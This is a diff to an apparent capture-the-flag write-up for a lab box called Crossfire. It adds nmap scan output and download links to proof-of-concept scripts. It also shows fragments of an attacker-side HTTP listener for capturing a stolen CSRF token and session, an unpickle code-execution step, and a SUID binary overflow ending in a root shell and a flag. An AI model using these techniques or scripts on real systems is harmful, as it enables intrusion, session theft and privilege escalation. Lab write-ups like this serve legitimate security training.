@@ -11,11 +11,17 @@ Crossfire is a support ticketing application on three vhosts. The support site a
 ## Recon
 
 ```bash
-$ nmap -Pn -p- --min-rate 2000 -T4 10.10.99.14
+# Nmap 7.98 scan initiated Sun Dec 13 15:37:58 2026 as: nmap -Pn -p- --min-rate 2000 -T4 -oN nmap_full.txt 10.10.99.14
+Warning: 10.10.99.14 giving up on port because retransmission cap hit (6).
+Nmap scan report for 10.10.99.14
+Host is up (0.21s latency).
+Not shown: 65034 closed tcp ports (conn-refused), 498 filtered tcp ports (no-response)
 PORT     STATE SERVICE
 22/tcp   open  ssh
 80/tcp   open  http
 8080/tcp open  http-proxy
+
+# Nmap done at Sun Dec 13 15:38:52 2026 -- 1 IP address (1 host up) scanned in 54.71 seconds
 ```
 
 Three vhosts share the host: crossfire.ulfr is a public marketing page, support.crossfire.ulfr has a ticket form with no account requirement, and admin.crossfire.ulfr serves /admin/login. We mapped all three to the IP. The support form is the surface that matters.
@@ -57,6 +63,8 @@ class H(http.server.BaseHTTPRequestHandler):
     def log_message(self, *a): pass
 http.server.ThreadingHTTPServer(("0.0.0.0", 8898), H).serve_forever()
 ```
+
+<strong>Download:</strong> [exfil.py](https://raw.githubusercontent.com/1nt1m4cy/CTFs/main/Nestcon/poc/crossfire/exfil.py)
 
 That gave us the CSRF value and the session pair the import endpoint checks. We replayed /api/import from our own box and the unpickle ran as support.
 
@@ -197,6 +205,8 @@ $ ls -la /usr/local/bin/maintctl
 -rwsr-xr-x 1 root root 14392 Nov 8 00:08 /usr/local/bin/maintctl
 ```
 
+<strong>Download:</strong> [drive.py](https://raw.githubusercontent.com/1nt1m4cy/CTFs/main/Nestcon/poc/crossfire/drive.py)
+
 maintctl is custom. We copied the binary off the box through a small POST listener and replayed it locally to pin the offsets.
 
 ```bash
@@ -300,6 +310,8 @@ ROOTCHECK
 uid=1000(support) gid=1000(support) euid=0(root) groups=1000(support)
 nestcon{crossfire_root_91a6e712366a}DONE
 ```
+
+<strong>Download:</strong> [cfx_pwn3.py](https://raw.githubusercontent.com/1nt1m4cy/CTFs/main/Nestcon/poc/crossfire/cfx_pwn3.py)
 
 The shell is real bash with euid 0. The sleep after the payload matters. Without it the overflow read eats the follow up commands and nothing comes back.
 
